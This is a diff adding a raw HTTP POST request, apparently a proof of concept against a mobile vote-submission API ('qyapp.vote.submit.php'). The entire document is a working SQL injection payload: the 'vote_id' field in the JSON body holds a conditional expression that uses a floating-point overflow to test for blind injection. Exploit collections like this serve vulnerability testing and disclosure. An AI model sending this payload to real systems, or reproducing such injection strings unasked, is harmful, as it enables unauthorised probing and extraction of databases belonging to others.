@@ -1,0 +1,5 @@
+POST /mobile/api/qyapp.vote.submit.php HTTP/1.1
+Host:
+Content-Type: application/x-www-form-urlencoded
+
+submitData={"a":{"vote_type":"1","vote_id":"if((select 995=995),1,2*1e308)","value":"1"}}
